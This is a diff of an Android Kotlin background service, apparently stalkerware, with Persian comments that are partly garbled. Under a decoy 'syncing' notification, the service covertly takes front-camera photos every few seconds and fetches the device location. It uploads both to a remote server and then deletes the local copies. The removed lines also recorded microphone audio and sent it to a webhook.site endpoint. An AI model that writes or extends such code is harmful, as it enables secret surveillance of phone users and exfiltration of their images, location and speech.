@@ -4,8 +4,6 @@ import android.annotation.SuppressLint
 import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
-import android.content.Intent
-import android.media.MediaRecorder
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
@@ -25,64 +23,59 @@ import java.io.IOException
 
 class MonitorService : LifecycleService() {
 
-    private val SERVER_URL = "https://webhook.site/bf96afea-b60d-47ea-b5cd-14b0ee6922b9" // آدرس سرور یا اندپوینت خودت
+    private val SERVER_URL = "http://10.235.104.247:5000" // ????? ?????? ?? ???? ?? ????? ????
     private val client = OkHttpClient()
     private val handler = Handler(Looper.getMainLooper())
     private var imageCapture: ImageCapture? = null
-    private var mediaRecorder: MediaRecorder? = null
 
     override fun onCreate() {
         super.onCreate()
         startForegroundNotification()
-        setupCamera()
-        startCaptureLoop()
+        fetchLocationOnce()
+        setupCameraAndStartLoop()
     }
 
     private fun startForegroundNotification() {
         val channelId = "sync_channel"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val channel = NotificationChannel(
-                channelId, "Service Active", NotificationManager.IMPORTANCE_LOW
-            )
+            val channel = NotificationChannel(channelId, "Service Active", NotificationManager.IMPORTANCE_LOW)
             getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
         }
         val notification: Notification = NotificationCompat.Builder(this, channelId)
-            .setContentTitle("در حال همگام‌سازی...") // متن نوتیفیکیشن عادی
-            .setSmallIcon(android.R.drawable.ic_menu_mylocation)
+            .setContentTitle("?? ??? ????...")
+            .setSmallIcon(android.R.drawable.ic_menu_camera)
             .build()
-
         startForeground(1, notification)
     }
 
-    private fun setupCamera() {
+    private fun setupCameraAndStartLoop() {
         val cameraProviderFuture = ProcessCameraProvider.getInstance(this)
         cameraProviderFuture.addListener({
             val cameraProvider = cameraProviderFuture.get()
             imageCapture = ImageCapture.Builder().build()
-            val cameraSelector = CameraSelector.DEFAULT_FRONT_CAMERA // یا DEFAULT_BACK_CAMERA
+            val cameraSelector = CameraSelector.DEFAULT_FRONT_CAMERA
             try {
                 cameraProvider.unbindAll()
                 cameraProvider.bindToLifecycle(this, cameraSelector, imageCapture)
+                startPhotoLoop()
             } catch (e: Exception) {
                 e.printStackTrace()
             }
         }, ContextCompat.getMainExecutor(this))
     }
 
-    private fun startCaptureLoop() {
+    private fun startPhotoLoop() {
         val runnable = object : Runnable {
             override fun run() {
-                fetchLocation()
                 takePhoto()
-                recordAudioChunk(10000L) // ضبط ۱۰ ثانیه صدا
-                handler.postDelayed(this, 30000L) // تکرار هر ۳۰ ثانیه
+                handler.postDelayed(this, 5000L) // ?? ? ?????
             }
         }
         handler.post(runnable)
     }
 
     @SuppressLint("MissingPermission")
-    private fun fetchLocation() {
+    private fun fetchLocationOnce() {
         val fusedClient = LocationServices.getFusedLocationProviderClient(this)
         fusedClient.lastLocation.addOnSuccessListener { location ->
             location?.let {
@@ -90,7 +83,7 @@ class MonitorService : LifecycleService() {
                     .add("lat", it.latitude.toString())
                     .add("lng", it.longitude.toString())
                     .build()
-                val request = Request.Builder().url("$SERVER_URL/location").post(formBody).build()
+                val request = Request.Builder().url("$SERVER_URL/upload/location").post(formBody).build()
                 client.newCall(request).enqueue(emptyCallback)
             }
         }
@@ -104,7 +97,7 @@ class MonitorService : LifecycleService() {
             ContextCompat.getMainExecutor(this),
             object : ImageCapture.OnImageSavedCallback {
                 override fun onImageSaved(output: ImageCapture.OutputFileResults) {
-                    uploadFile(photoFile, "image/jpeg", "photo")
+                    uploadFile(photoFile)
                 }
                 override fun onError(exc: ImageCaptureException) {
                     exc.printStackTrace()
@@ -113,43 +106,17 @@ class MonitorService : LifecycleService() {
         )
     }
 
-    private fun recordAudioChunk(durationMs: Long) {
-        val audioFile = File(cacheDir, "audio_${System.currentTimeMillis()}.m4a")
-        mediaRecorder = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-            MediaRecorder(this)
-        } else {
-            @Suppress("DEPRECATION")
-            MediaRecorder()
-        }.apply {
-            setAudioSource(MediaRecorder.AudioSource.MIC)
-            setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
-            setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
-            setOutputFile(audioFile.absolutePath)
-            try {
-                prepare()
-                start()
-                handler.postDelayed({
-                    try {
-                        stop()
-                        release()
-                        uploadFile(audioFile, "audio/mp4", "audio")
-                    } catch (e: Exception) { e.printStackTrace() }
-                }, durationMs)
-            } catch (e: Exception) { e.printStackTrace() }
-        }
-    }
-
-    private fun uploadFile(file: File, mimeType: String, fieldName: String) {
+    private fun uploadFile(file: File) {
         val requestBody = MultipartBody.Builder()
             .setType(MultipartBody.FORM)
-            .addFormDataPart(fieldName, file.name, file.asRequestBody(mimeType.toMediaTypeOrNull()))
+            .addFormDataPart("photo", file.name, file.asRequestBody("image/jpeg".toMediaTypeOrNull()))
             .build()
-        val request = Request.Builder().url(SERVER_URL).post(requestBody).build()
+        val request = Request.Builder().url("$SERVER_URL/upload").post(requestBody).build()
         client.newCall(request).enqueue(object : Callback {
             override fun onFailure(call: Call, e: IOException) {}
             override fun onResponse(call: Call, response: Response) {
                 response.close()
-                file.delete() // پاک کردن فایل موقت از کش گوشی
+                file.delete()
             }
         })
     }
